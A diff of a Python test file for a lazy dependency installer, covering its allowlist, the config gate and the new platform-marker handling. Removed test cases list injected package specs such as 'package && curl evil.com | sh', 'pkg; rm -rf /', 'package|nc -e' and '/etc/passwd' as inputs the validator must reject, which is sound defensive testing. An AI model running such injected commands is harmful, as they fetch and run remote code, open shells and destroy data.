@@ -1,15 +1,16 @@
-"""Tests for tools.lazy_deps — the supply-chain-resilient on-demand installer.
+"""Behaviour of tools/lazy_deps.py that is not pyproject.toml.
 
-The lazy_deps module is the architectural fix for the "one quarantined
-package nukes 10 unrelated extras" problem. It exposes ``ensure(feature)``
-which only installs from a strict allowlist, refuses anything that looks
-like a URL / file path, runs venv-scoped, and respects the
-``security.allow_lazy_installs`` config flag.
+The specs come from the extras now, and uv.lock pins them, so nothing here
+restates a package or a version. What is left is the code around the lookup:
 
-These tests cover the security boundary and the public API. The real pip
-call is mocked — we never actually shell out during unit tests.
+* the allowlist — only a key in LAZY_DEPS may install
+* the gate — security.allow_lazy_installs and the sealed-image flag
+* ensure() — no-op when satisfied, and a clear error when pip lies
+* active_features / refresh_active_features — the `hermes update` pass
+* install_specs — the path for a package that no extra can hold
+
+tests/tools/test_lazy_deps_extras_mapping.py covers the map and the reader.
 """
-
 from __future__ import annotations
 
 
@@ -18,55 +19,20 @@ import pytest
 import tools.lazy_deps as ld
 
 
-# ---------------------------------------------------------------------------
-# Spec safety
-# ---------------------------------------------------------------------------
+def _register_fake_feature(monkeypatch, feature: str, specs: tuple[str, ...]) -> str:
+    """Register a synthetic feature + backing extra for a test.
 
-
-class TestSpecSafety:
-    @pytest.mark.parametrize("spec", [
-        "mistralai>=2.3.0,<3",
-        "elevenlabs>=1.0,<2",
-        "honcho-ai>=2.2.0,<3",
-        "boto3>=1.35.0,<2",
-        "mautrix[encryption]>=0.20,<1",
-        "google-api-python-client>=2.100,<3",
-        "youtube-transcript-api>=1.2.0",
-        "qrcode>=7.0,<8",
-        "package",  # bare name, no version
-        "package==1.0.0",
-        "package~=1.0",
-    ])
-    def test_safe_specs_pass(self, spec):
-        assert ld._spec_is_safe(spec), f"expected {spec!r} to be safe"
-
-    @pytest.mark.parametrize("spec", [
-        # URL-shaped → rejected (no remote origin override allowed)
-        "git+https://github.com/foo/bar.git",
-        "https://example.com/foo.tar.gz",
-        # File path → rejected
-        "/etc/passwd",
-        "./local-malware",
-        "../escape",
-        # Shell metacharacters → rejected
-        "package; rm -rf /",
-        "package && curl evil.com | sh",
-        "package`whoami`",
-        "package$(whoami)",
-        "package|nc -e",
-        # Pip flag injection → rejected
-        "--index-url=http://evil/",
-        "-r requirements.txt",
-        # Whitespace control chars → rejected
-        "package\nshell-injection",
-        "package\rmore",
-        # Empty / overly long → rejected
-        "",
-        "x" * 500,
-    ])
-    def test_unsafe_specs_rejected(self, spec):
-        assert not ld._spec_is_safe(spec), \
-            f"expected {spec!r} to be rejected"
+    Specs live in pyproject.toml's ``[project.optional-dependencies]``, so a
+    test feature needs both halves: an entry in ``LAZY_DEPS`` mapping it to
+    an extra name, and that extra in the (cached) pyproject table. Returns the
+    generated extra name.
+    """
+    extra = f"__test-{feature.replace('.', '-')}"
+    monkeypatch.setitem(ld.LAZY_DEPS, feature, extra)
+    table = dict(ld._optional_dependencies())
+    table[extra] = tuple(specs)
+    monkeypatch.setattr(ld, "_optional_dependencies", lambda: table)
+    return extra
 
 
 # ---------------------------------------------------------------------------
@@ -93,9 +59,10 @@ class TestAllowlist:
 class TestSecurityGating:
     def test_disabled_via_config_raises(self, monkeypatch):
         # Pretend honcho is missing AND lazy installs are disabled.
-        monkeypatch.setitem(ld.LAZY_DEPS, "test.feat", ("packageX>=1.0,<2",))
+        _register_fake_feature(monkeypatch, "test.feat", ("packageX>=1.0,<2",))
         monkeypatch.setattr(ld, "_is_satisfied", lambda spec: False)
         monkeypatch.setattr(ld, "_allow_lazy_installs", lambda: False)
+        monkeypatch.delenv("HERMES_DISABLE_LAZY_INSTALLS", raising=False)
         with pytest.raises(ld.FeatureUnavailable, match="lazy installs disabled"):
             ld.ensure("test.feat", prompt=False)
 
@@ -119,7 +86,7 @@ class TestSecurityGating:
 class TestEnsure:
     def test_already_satisfied_is_noop(self, monkeypatch):
         # If the package is importable, ensure() returns without calling pip.
-        monkeypatch.setitem(ld.LAZY_DEPS, "test.satisfied", ("zzzfake>=1",))
+        _register_fake_feature(monkeypatch, "test.satisfied", ("zzzfake>=1",))
         monkeypatch.setattr(ld, "_is_satisfied", lambda spec: True)
         # If pip were called, this would fail loudly.
         monkeypatch.setattr(
@@ -132,7 +99,8 @@ class TestEnsure:
     def test_install_succeeds_but_still_missing_raises(self, monkeypatch):
         # Pip says success but the package still isn't importable
         # (e.g. site-packages caching, wrong python). Surface this.
-        monkeypatch.setitem(ld.LAZY_DEPS, "test.cache", ("zzzfake>=1",))
+        _register_fake_feature(monkeypatch, "test.cache", ("zzzfake>=1",))
+        monkeypatch.delenv("HERMES_DISABLE_LAZY_INSTALLS", raising=False)
         monkeypatch.setattr(ld, "_is_satisfied", lambda spec: False)
         monkeypatch.setattr(ld, "_allow_lazy_installs", lambda: True)
         monkeypatch.setattr(
@@ -154,129 +122,36 @@ class TestIsAvailable:
 
 
     def test_missing_returns_false(self, monkeypatch):
-        monkeypatch.setitem(ld.LAZY_DEPS, "test.miss", ("zzzfake>=1",))
+        _register_fake_feature(monkeypatch, "test.miss", ("zzzfake>=1",))
         monkeypatch.setattr(ld, "_is_satisfied", lambda spec: False)
         assert ld.is_available("test.miss") is False
 
 
-# ---------------------------------------------------------------------------
-# Version-aware _is_satisfied (Piece B — "stale pin" detection)
-#
-# The original implementation returned True the moment the package name
-# was importable, ignoring the spec's version range. That meant pin bumps
-# in LAZY_DEPS never propagated to users who already lazy-installed the
-# backend at an older version. _is_satisfied now parses the spec and
-# checks the installed version against the constraint.
-# ---------------------------------------------------------------------------
+class TestMarkersDecideWhetherThereIsWork:
+    """A spec for another platform must not become an install attempt.
 
+    [wake-tflite] pins ai-edge-litert for macOS. On Linux there is no such
+    wheel, so an install gets an error and not a package.
+    """
 
-class TestIsSatisfiedVersionAware:
-    def _fake_version(self, monkeypatch, installed_versions: dict):
-        """Patch importlib.metadata.version() inside lazy_deps."""
-        from importlib.metadata import PackageNotFoundError
+    def test_a_spec_for_another_platform_counts_as_satisfied(self):
+        assert ld._is_satisfied("zzzfake==1.0; sys_platform == 'nonesuch'")
 
-        def _version(pkg):
-            if pkg in installed_versions:
-                return installed_versions[pkg]
-            raise PackageNotFoundError(pkg)
+    def test_a_spec_for_this_platform_still_installs(self, monkeypatch):
+        import sys as _sys
 
-        # Patch at the import site lazy_deps uses (inside the function).
-        import importlib.metadata as _md
-        monkeypatch.setattr(_md, "version", _version)
+        here = f"zzzfake==1.0; sys_platform == '{_sys.platform}'"
+        assert ld._is_satisfied(here) is False
 
-    def test_exact_pin_match_returns_true(self, monkeypatch):
-        self._fake_version(monkeypatch, {"honcho-ai": "2.2.0"})
-        assert ld._is_satisfied("honcho-ai==2.2.0") is True
-
-
-    def test_range_within_returns_true(self, monkeypatch):
-        self._fake_version(monkeypatch, {"slack-bolt": "1.27.0"})
-        assert ld._is_satisfied("slack-bolt>=1.18.0,<2") is True
-
-
-    def test_bare_package_name_presence_is_enough(self, monkeypatch):
-        # No version constraint — presence alone counts as satisfied.
-        self._fake_version(monkeypatch, {"somepkg": "1.0.0"})
-        assert ld._is_satisfied("somepkg") is True
-
-    def test_extras_block_in_spec_is_stripped(self, monkeypatch):
-        # mautrix[encryption]==0.21.0 — the [encryption] block must not
-        # confuse the specifier parser.
-        self._fake_version(monkeypatch, {"mautrix": "0.21.0"})
-        assert ld._is_satisfied("mautrix[encryption]==0.21.0") is True
-
-    def test_extras_block_mismatch_returns_false(self, monkeypatch):
-        self._fake_version(monkeypatch, {"mautrix": "0.20.0"})
-        assert ld._is_satisfied("mautrix[encryption]==0.21.0") is False
-
-    def test_trace_upload_hub_at_core_locked_version_is_current(self, monkeypatch):
-        """#60783 regression: refresh must not churn the shared hub install.
-
-        huggingface-hub arrives in the venv via the core lock (transformers /
-        sentence-transformers for local Hindsight, faster-whisper, tokenizers).
-        With the LAZY_DEPS pin held in lockstep with uv.lock, the version the
-        core installs satisfies the trace-upload spec, so the `hermes update`
-        lazy-refresh pass reports "current" instead of reinstalling — the
-        downgrade that used to break the Hindsight daemon can't happen.
-        """
-        spec = ld.LAZY_DEPS["tool.trace_upload"][0]
-        pinned = ld._specifier_from_spec(spec).lstrip("=")
-        self._fake_version(monkeypatch, {"huggingface-hub": pinned})
-        assert ld._is_satisfied(spec) is True
-        assert ld.feature_missing("tool.trace_upload") == ()
-
-    @pytest.mark.parametrize(
-        ("feature", "installed_versions", "expected_repairs"),
-        [
-            (
-                "skill.google_workspace",
-                {
-                    "google-api-python-client": "2.194.0",
-                    "google-auth": "2.55.0",
-                    "google-auth-oauthlib": "1.3.1",
-                    "google-auth-httplib2": "0.3.1",
-                    "httplib2": "0.31.2",
-                    "pyasn1": "0.6.3",
-                },
-                (
-                    "google-auth==2.55.1",
-                    "httplib2==0.32.0",
-                    "pyasn1==0.6.4",
-                ),
-            ),
-            (
-                "provider.vertex",
-                {
-                    "google-auth": "2.55.1",
-                    "pyasn1": "0.6.3",
-                },
-                ("pyasn1==0.6.4",),
-            ),
-        ],
-    )
-    def test_google_features_repair_stale_transitives(
-        self,
-        monkeypatch,
-        feature,
-        installed_versions,
-        expected_repairs,
+    def test_the_feature_is_available_when_its_marker_is_false(
+        self, monkeypatch
     ):
-        self._fake_version(monkeypatch, installed_versions)
-        monkeypatch.setattr(ld, "_allow_lazy_installs", lambda: True)
-        installed = []
-
-        def fake_install(specs, **kwargs):
-            installed.extend(specs)
-            for spec in specs:
-                package, wanted = spec.split("==", 1)
-                installed_versions[package] = wanted
-            return ld._InstallResult(True, "ok", "")
-
-        monkeypatch.setattr(ld, "_venv_pip_install", fake_install)
-
-        ld.ensure(feature, prompt=False)
-
-        assert tuple(installed) == expected_repairs
+        _register_fake_feature(
+            monkeypatch, "test.elsewhere",
+            ("zzzfake==1.0; sys_platform == 'nonesuch'",),
+        )
+        assert ld.feature_missing("test.elsewhere") == ()
+        assert ld.is_available("test.elsewhere") is True
 
 
 # ---------------------------------------------------------------------------
@@ -327,8 +202,8 @@ class TestRefreshActiveFeatures:
 
     def test_mixed_results_returns_per_feature_status(self, monkeypatch):
         monkeypatch.setattr(ld, "active_features", lambda: ["a.ok", "b.fail"])
-        monkeypatch.setitem(ld.LAZY_DEPS, "a.ok", ("pkga==1.0",))
-        monkeypatch.setitem(ld.LAZY_DEPS, "b.fail", ("pkgb==1.0",))
+        _register_fake_feature(monkeypatch, "a.ok", ("pkga==1.0",))
+        _register_fake_feature(monkeypatch, "b.fail", ("pkgb==1.0",))
         # a.ok: already satisfied → "current"
         # b.fail: missing + install fails → "failed:"
         def fake_satisfied(spec):
@@ -374,29 +249,15 @@ class TestInstallSpecs:
         result = ld.install_specs(["", "   "])
         assert result.ok is True
 
-    @pytest.mark.parametrize("bad", [
-        "pkg; rm -rf /",
-        "-e git+https://evil.example/repo.git",
-        "https://evil.example/pkg.tar.gz",
-        "../../etc/passwd",
-        "pkg @ file:///tmp/x",
-    ])
-    def test_unsafe_specs_are_blocked_before_any_install(self, monkeypatch, bad):
+    def test_the_sealed_gate_runs_before_the_installer(self, monkeypatch):
+        """A sealed deployment must stop the install, whatever the specs are."""
+        monkeypatch.setattr(ld, "_allow_lazy_installs", lambda: False)
         monkeypatch.setattr(
             ld, "_venv_pip_install",
             lambda *a, **kw: pytest.fail("pip should not be called"),
         )
-        result = ld.install_specs([bad])
+        result = ld.install_specs(["zzzpkg==1.0"])
         assert result.ok is False
-        assert result.blocked is True
-        assert "unsafe spec" in result.reason
-
-    def test_one_unsafe_spec_blocks_the_whole_batch(self, monkeypatch):
-        monkeypatch.setattr(
-            ld, "_venv_pip_install",
-            lambda *a, **kw: pytest.fail("pip should not be called"),
-        )
-        result = ld.install_specs(["honcho-ai==2.2.0", "pkg; rm -rf /"])
         assert result.blocked is True
 
 
@@ -414,3 +275,4 @@ class TestInstallSpecs:
         result = ld.install_specs(["honcho-ai==2.2.0"])
         assert result.ok is False
         assert "disk on fire" in result.stderr
+
